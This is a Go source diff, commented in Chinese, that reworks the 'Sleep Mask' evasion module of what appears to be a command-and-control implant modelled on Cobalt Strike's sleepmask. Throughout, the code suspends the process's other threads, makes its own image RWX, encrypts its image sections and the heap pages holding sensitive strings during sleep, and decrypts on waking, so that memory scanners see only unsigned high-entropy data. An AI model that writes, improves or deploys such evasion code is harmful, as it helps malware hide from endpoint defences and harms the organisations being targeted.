@@ -9,24 +9,28 @@ package main
 // 很容易被识别。Sleep Mask 的思路是：休眠期间把自身映像的节数据加密，醒来前
 // 原样解回，扫描器看到的是一段无签名的高熵数据。
 //
-// 执行模型（关键设计，1.9.1 起）：
+// 执行模型（1.9.2 起，参考 Cobalt Strike 的 in-thread sleepmask）：
 //
-//	Go 侧：准备排除范围/上下文 → 打开同进程其它线程句柄 → 把映像节改成 RWX →
-//	      预挂起除调用方与掩码线程外的全部线程并静置 → 校验线程集合 →
-//	      NtResumeThread(掩码线程) → WaitForSingleObject
-//	机器码：挂起已挂起线程（二次计数）+ 调用方 → 静置 50ms → 加密各节/堆 →
-//	       NtDelayExecution → 解密 → 对全部句柄各恢复一次 → 线程退出
-//	Go 侧：醒来后恢复预挂起线程 → 恢复页保护 / 关闭句柄，继续心跳
+//	Go 侧：准备排除范围/上下文 → 打开同进程线程句柄 → 把映像节改成 RWX →
+//	      预挂起除调用方外的全部线程并静置 → 校验线程集合 →
+//	      在调用方线程直接进入机器码（callMaskStub，不创建掩码线程）
+//	机器码：加密映像节/选定堆页 → NtDelayExecution → 解密 → 返回调用方
+//	Go 侧：恢复预挂起线程 → 恢复页保护 / 关闭句柄，继续心跳
 //
-// 为什么挂起/加密/解密都放在机器码里做：
+// 为什么采用 in-thread 模型：
 //   - 若在 Go 里先挂起线程再加密，加密期间只要还有 Go 代码执行（反射调机器码、
 //     日志、fmt、GC 辅助），就可能撞上被挂起线程持有的运行时锁 → 死锁；或
 //     GC/异步抢占把 goroutine 停在半路 → 崩溃。
-//   - 机器码线程是裸 Windows 线程，不参与 Go 调度；它挂起所有 Go 线程后独占
-//     运行，不碰 Go 堆、不碰 Go 运行时锁，因此没有上述竞态。
-//   - Go 侧预挂起其它线程后只做极少量系统调用（静置、重新枚举、恢复掩码线程、
-//     进入内核等待），不分配 Go 堆、不写日志；调用方随后由掩码线程挂起，加密
-//     窗口内不执行 Go 代码。
+//   - Cobalt Strike 的 sleep_mask 由 Beacon 线程自己调用：mask → sleep → unmask，
+//     不创建独立掩码线程，也不让调用方阻塞在 Go 的 syscall 封装里（否则 Go
+//     runtime 会以为该 M 进入阻塞系统调用而新起 M 线程，新线程可能在密文页上
+//     执行）。我们保留同样的 in-thread 语义，只是在进入机器码前预挂起 Go 的
+//     其它线程，因为 Go runtime 本身是多线程的。
+//   - Go 侧预挂起后只做静置/线程集合校验，随后直接 CALL 机器码；加密窗口内
+//     调用方在裸机器码中，不执行 Go 代码，也不触发 Go 调度器新建线程。
+//   - Cobalt Strike 只加密 Beacon 映像节与显式堆记录；本实现默认堆模式为
+//     needles（只加密敏感字符串所在页），不把所有私有内存（含新起线程栈/系统
+//     私有页）一并加密。full 仅显式 opt-in。
 //
 // 其它要点：
 //   - 自身映像定位不依赖 GetModuleHandle(NULL)：反射加载的载荷不是已登记模块，
@@ -762,8 +766,8 @@ func (a *x64Asm) resolve() ([]byte, error) {
 
 // runStubOnThread 用 CreateThread 在独立原生线程里执行机器码，并等待其结束。
 //
-// 只用于单元测试（自定义机器码上下文）；生产路径见 sleepMasked：它先以挂起状态
-// 创建掩码线程（以便把线程栈/TEB 排除在堆加密之外），填好上下文后再恢复运行。
+// 只用于单元测试（自定义机器码上下文）；生产路径由调用方线程直接进入机器码
+// （callMaskStub），不创建独立掩码线程。
 func runStubOnThread(stub, ctx uintptr, timeout time.Duration) error {
 	var tid uint32
 	th, _, lastErr := smCreateThread.Call(0, 0, stub, ctx, 0, uintptr(unsafe.Pointer(&tid)))
@@ -782,9 +786,11 @@ func runStubOnThread(stub, ctx uintptr, timeout time.Duration) error {
 	}
 }
 
-// ---- 堆加密（敏感字符串副本 / 私有堆）支持 ----
+// callMaskStub 在调用方 Go 线程上直接执行 Sleep Mask 机器码（实现在
+// maskcall_windows_amd64.s）。进入前其它线程已挂起；返回时映像/堆已解密。
+func callMaskStub(ctx uintptr, stub uintptr)
 
-const createSuspended = 0x00000004
+// ---- 堆加密（敏感字符串副本 / 私有堆）支持 ----
 
 func alignDown(v, a uintptr) uintptr { return v &^ (a - 1) }
 func alignUp(v, a uintptr) uintptr   { return (v + a - 1) &^ (a - 1) }
@@ -1018,8 +1024,10 @@ func imageHeadersRegion() maskRegion {
 
 // planHeapMask 规划堆加密范围。
 //
-// auto 模式：私有已提交内存总量 <= 64MB（独立 exe / 注入进程）时全堆加密；
-// 否则（如 powershell 宿主，CLR 堆很大）只加密敏感字符串所在的页。
+// auto（缺省，1.9.2 起）：采用 needles，只加密敏感字符串所在页，避免把所有
+// 私有内存（含未知/新起 OS 线程的栈、系统私有页）一起加密；这与 Cobalt Strike
+// sleepmask 只处理显式给出的映像节/堆记录列表的思路一致。需要加密全部私有堆时
+// 显式设置 sleep_mask_heap=full（风险自担；新线程栈可能被一并加密）。
 func planHeapMask(exclusions []maskRegion, imageBase, imageSize uintptr) ([]maskRegion, string, uintptr, error) {
 	mode := strings.ToLower(strings.TrimSpace(maskHeapModeOption))
 	if env := strings.ToLower(strings.TrimSpace(os.Getenv("XT_SLEEP_MASK_HEAP"))); env != "" {
@@ -1031,7 +1039,7 @@ func planHeapMask(exclusions []maskRegion, imageBase, imageSize uintptr) ([]mask
 	if mode != "full" && mode != "needles" {
 		mode = "auto"
 	}
-	regions, totalPrivate := commitPrivateRegions()
+	regions, _ := commitPrivateRegions()
 	if len(regions) == 0 {
 		return nil, "off", 0, nil
 	}
@@ -1041,11 +1049,7 @@ func planHeapMask(exclusions []maskRegion, imageBase, imageSize uintptr) ([]mask
 		return nil, "off", 0, nil
 	}
 	if mode == "auto" {
-		if totalPrivate <= maskHeapFullMaxTotal {
-			mode = "full"
-		} else {
-			mode = "needles"
-		}
+		mode = "needles"
 	}
 	if mode == "full" {
 		regionMax := uintptr(maskHeapRegionMax)
@@ -1208,16 +1212,6 @@ func scanSensitivePages(regions []maskRegion) ([]maskRegion, uintptr) {
 	return append([]maskRegion(nil), pages...), scanned
 }
 
-// createMaskThreadSuspended 以挂起状态创建掩码线程（便于先排除它的栈/TEB）。
-func createMaskThreadSuspended(stub, ctx uintptr) (syscall.Handle, uint32, error) {
-	var tid uint32
-	th, _, lastErr := smCreateThread.Call(0, 0, stub, ctx, createSuspended, uintptr(unsafe.Pointer(&tid)))
-	if th == 0 {
-		return 0, 0, fmt.Errorf("创建掩码线程失败：%v", lastErr)
-	}
-	return syscall.Handle(th), tid, nil
-}
-
 // sleepMasked 执行一轮「挂起线程 → 加密映像/堆 → 休眠 → 解密 → 恢复线程」。
 func sleepMasked(d time.Duration) error {
 	if d <= 0 {
@@ -1245,46 +1239,9 @@ func sleepMasked(d time.Duration) error {
 		return errors.New("自身映像定位失败")
 	}
 
-	// 0) 先以挂起状态创建掩码线程，再规划加密范围。
-	//
-	// 必须在规划**之前**创建：Win7 上线程创建可能复用已有的已提交内存
-	//（TEB / 线程栈落在既有私有区域里）。若先规划再创建，掩码线程自己的
-	// 栈或 TEB 会被一起加密——机器码一执行就 0xC0000005 或整进程冻结
-	//（实测 Win7 上偶发）。创建后 maskThreadExclusions 会把它的 TEB/栈
-	// 一并排除。
-	maskHandle, maskTID, err := createMaskThreadSuspended(stub, arenaAddr)
-	if err != nil {
-		return err
-	}
-	maskResumed := false
-	defer func() {
-		if !maskResumed {
-			smTerminateThread.Call(uintptr(maskHandle), 1)
-		}
-		syscall.CloseHandle(maskHandle)
-	}()
-	maskDebug("stage: created suspended mask thread tid=%d", maskTID)
-
-	// 1) 排除范围：自身映像、上下文页、跳板页、PEB、各线程 TEB/栈
-	//   （含刚创建的挂起掩码线程）。
+	// 0) 排除范围：自身映像、上下文页、跳板页、PEB、各线程 TEB/栈
+	//   （含调用方线程；机器码直接在调用方线程上执行）。
 	exclusions := maskThreadExclusions(imageBase, uintptr(imageSize), arenaAddr, stub)
-	maskTEB, maskStackLo, maskStackHi, maskInfoOK := threadInfo(maskTID)
-	if maskInfoOK {
-		// 显式把掩码线程自己的 TEB/栈加入排除：它马上要在加密窗口内运行，
-		// 一旦被列入加密范围就会在取指/访问栈时崩溃（0xC0000005/0xC0000096）。
-		exclusions = appendThreadExclusions(exclusions, maskTEB, maskStackLo, maskStackHi)
-	}
-	if sleepMaskVerbose() {
-		inSnapshot := false
-		for _, tid := range enumerateSelfThreads(make([]uint32, 0, sleepMaskMaxThreads)) {
-			if tid == maskTID {
-				inSnapshot = true
-				break
-			}
-		}
-		log.Printf("[stealth] mask-thread tid=%d inSnapshot=%v teb=0x%X stack=0x%X-0x%X infoOK=%v",
-			maskTID, inSnapshot, maskTEB, maskStackLo, maskStackHi, maskInfoOK)
-	}
 	var exSum uintptr
 	for _, e := range exclusions {
 		exSum += e.size
@@ -1318,20 +1275,12 @@ func sleepMasked(d time.Duration) error {
 	}
 	maskDebug("stage: regions=%d bytes=%d", len(regions), regionSum)
 
-	// 4) 打开除掩码线程本身以外所有线程的句柄——**包括调用方 Go 线程**。
-	//
-	// 掩码线程会先挂起所有线程（含调用方），再加密映像/堆；调用方被挂起后
-	// 不会在加密窗口内继续执行 Go 代码，等解密完成后再被恢复。若排除调用方，
-	// 它从 NtResumeThread 返回到进入 WaitForSingleObject 之间存在极小的 Go 代码
-	// 执行窗口，一旦掩码线程先完成加密，调用方就会在密文页上取指，表现为
-	// 0xC0000096/0xC0000005 静默退出（实测偶发）。挂起调用方后该竞态消失。
+	// 4) 打开当前所有线程的句柄（含调用方；调用方不挂起，其余线程在进入
+	//    in-thread 机器码前由调用方预挂起）。
 	tids := enumerateSelfThreads(make([]uint32, 0, sleepMaskMaxThreads))
 	handles := make([]syscall.Handle, 0, len(tids))
 	handleTIDs := make([]uint32, 0, len(tids))
 	for _, tid := range tids {
-		if tid == maskTID {
-			continue
-		}
 		h, oerr := ntOpenThread(tid, ntAccessThreadSuspendResume)
 		if oerr != nil {
 			for _, hh := range handles {
@@ -1396,68 +1345,26 @@ func sleepMasked(d time.Duration) error {
 	binary.LittleEndian.PutUint32(ctx[0x18:], ssnDelay)
 	binary.LittleEndian.PutUint32(ctx[0x1C:], ssnSuspend)
 	binary.LittleEndian.PutUint32(ctx[0x20:], ssnResume)
-	handleArr := unsafe.Slice((*uintptr)(unsafe.Add(arena, maskHandlesOff)), len(handles))
-	for i, h := range handles {
-		handleArr[i] = uintptr(h)
-	}
-	binary.LittleEndian.PutUint64(ctx[0x28:], uint64(len(handles)))
-	binary.LittleEndian.PutUint64(ctx[0x30:], uint64(arenaAddr+maskHandlesOff))
+	// 机器码直接在调用方线程上执行：不需要它再挂起/恢复线程（其它线程由
+	// 调用方在进入机器码前挂起），handleCount=0；静置等待也在 Go 侧完成。
+	binary.LittleEndian.PutUint64(ctx[0x28:], 0)
+	binary.LittleEndian.PutUint64(ctx[0x30:], 0)
 	entryArr := unsafe.Slice((*uint64)(unsafe.Add(arena, maskEntriesOff)), len(regions)*2)
 	for i, r := range regions {
 		entryArr[i*2] = uint64(r.addr)
 		entryArr[i*2+1] = uint64(r.size)
 	}
 	binary.LittleEndian.PutUint64(ctx[0x38:], uint64(arenaAddr+maskEntriesOff))
-	// 挂起后等待 50ms 再加密：NtSuspendThread 是异步语义，目标线程可能仍在
-	// 从用户态返回内核的途中；不等待时偶发在密文页上取指（0xC0000005/0xC0000096）。
-	binary.LittleEndian.PutUint64(ctx[0x40:], uint64(-(50*time.Millisecond).Nanoseconds()/100))
+	binary.LittleEndian.PutUint64(ctx[0x40:], 0)
 
 	maskPlanInfo = fmt.Sprintf("heap=%s/image=%d regions=%d heapBytes=%d", heapMode, len(imageRegions), len(regions), heapBytes)
 	if sleepMaskVerbose() {
-		log.Printf("[stealth] sleep-mask 开始：%s / 挂起 %d 线程 / %s", maskPlanInfo, len(handles), d)
+		log.Printf("[stealth] sleep-mask 开始：%s / 预挂起 %d 线程 / %s", maskPlanInfo, len(handles)-1, d)
 	}
 
-	// 7) 恢复掩码线程并立即等待。掩码线程会先挂起包括调用方在内的所有其它
-	// 线程，然后才加密；调用方不可能在加密窗口内执行 Go 代码。恢复后调用方
-	// 再进入 WaitForSingleObject，等待掩码线程完成解密与恢复。
-	maskDebug("stage: about to resume mask thread")
-	// 挂起前最后确认一次线程集合：若 Go runtime 在规划/分配阶段新起了线程，
-	// 它既不在 handles 里，也不在 exclusions 里；此时直接开加密会让新线程在
-	// 密文页上运行（实测 0xC0000005/0xC0000096）。发现新线程就跳过本轮混淆，
-	// 由上层回退普通睡眠，下一轮再尝试。
-	finalTIDs := enumerateSelfThreads(make([]uint32, 0, sleepMaskMaxThreads))
-	newTIDs := make([]uint32, 0, 4)
-	for _, ftid := range finalTIDs {
-		if ftid == maskTID {
-			continue
-		}
-		known := false
-		for _, tid := range tids {
-			if tid == ftid {
-				known = true
-				break
-			}
-		}
-		if !known {
-			newTIDs = append(newTIDs, ftid)
-		}
-	}
-	if len(newTIDs) > 0 {
-		if sleepMaskVerbose() {
-			log.Printf("[stealth] 线程集合变化：新增 %v，跳过本轮 sleep-mask", newTIDs)
-		}
-		restoreProtect()
-		return fmt.Errorf("线程集合在挂起前发生变化（新增 %v），跳过本轮睡眠混淆", newTIDs)
-	}
-	// 7.1) 先由调用方把其它线程全部挂起并静置，再恢复掩码线程：
-	//
-	// 仅靠掩码线程逐个 NtSuspendThread 存在竞态：在它挂起完最后一个线程之前，
-	// 仍可能有个别 Go 线程在跑并新起线程（新线程不在 handles / exclusions 中，
-	// 随后会在密文页上执行，表现为 0xC0000005 / 0xC0000096 / 0xC000001D）。
-	// 调用方先把其余线程全部挂起并等 50ms，此时除调用方外没有 Go 线程能运行；
-	// 掩码线程只需再挂起调用方；等掩码线程结束后调用方再把这些线程恢复。
-	// 预挂起期间调用方不分配 Go 堆对象、不写日志，避免撞上被挂起线程持有的
-	// runtime 锁。
+	// 7) 调用方先挂起其余全部线程、静置 50ms，再校验一次线程集合；出现新线程
+	//    就跳过本轮。这里沿用预挂起模型，但机器码改为在调用方线程上执行，
+	//    不再创建独立掩码线程，也不再经过 Go 的阻塞系统调用封装。
 	curTIDVal, _, _ := smGetCurTID.Call()
 	curTID := uint32(curTIDVal)
 	preSus := make([]syscall.Handle, 0, len(handles))
@@ -1468,6 +1375,7 @@ func sleepMasked(d time.Duration) error {
 		preSus = preSus[:0]
 	}
 	postTIDs := make([]uint32, 0, sleepMaskMaxThreads)
+	maskDebug("stage: pre-suspending other threads")
 	for i, h := range handles {
 		if i < len(handleTIDs) && handleTIDs[i] == curTID {
 			continue
@@ -1481,9 +1389,6 @@ func sleepMasked(d time.Duration) error {
 	hasNewThread := false
 	var firstNewTID uint32
 	for _, ptid := range postTIDs {
-		if ptid == maskTID {
-			continue
-		}
 		known := false
 		for _, tid := range tids {
 			if tid == ptid {
@@ -1505,28 +1410,16 @@ func sleepMasked(d time.Duration) error {
 		}
 		return fmt.Errorf("线程集合在挂起后发生变化（新增 tid=%d），跳过本轮睡眠混淆", firstNewTID)
 	}
-	if rerr := ntResumeThread(maskHandle); rerr != nil {
-		resumePreSus()
-		restoreProtect()
-		return fmt.Errorf("恢复掩码线程失败：%v", rerr)
-	}
-	maskResumed = true
-	r, _, _ := smWaitSingle.Call(uintptr(maskHandle), uintptr((d + 30*time.Second).Milliseconds()))
+
+	// 8) 在调用方线程直接进入机器码：加密 → NtDelayExecution → 解密 → 返回。
+	//    这是与 Cobalt Strike sleepmask 一致的 in-thread 模型：不创建独立掩码
+	//    线程、不让调用方进入 Go 的阻塞系统调用封装，因此 Go runtime 不会在
+	//    加密窗口内新起 M 线程；其它 Go 线程已全部预挂起。
+	callMaskStub(arenaAddr, stub)
+	// 映像/堆已经解密，先恢复其它 Go 线程，再恢复页保护并写日志。
 	resumePreSus()
-	maskDebug("stage: wait returned r=%d", r)
 	restoreProtect()
-	maskDebug("stage: protections restored")
-	if r == 0x102 { // WAIT_TIMEOUT
-		smTerminateThread.Call(uintptr(maskHandle), 1)
-		// 超时被杀时掩码线程可能没来得及恢复它挂起的线程；再补一次恢复。
-		for _, h := range handles {
-			_ = ntResumeThread(h)
-		}
-		return errors.New("掩码线程超时")
-	}
-	if r != 0 {
-		return fmt.Errorf("等待掩码线程失败：%d", r)
-	}
+	maskDebug("stage: in-thread mask stub returned")
 	if sleepMaskVerbose() {
 		log.Printf("[stealth] sleep-mask 结束（%s）", maskPlanInfo)
 	}
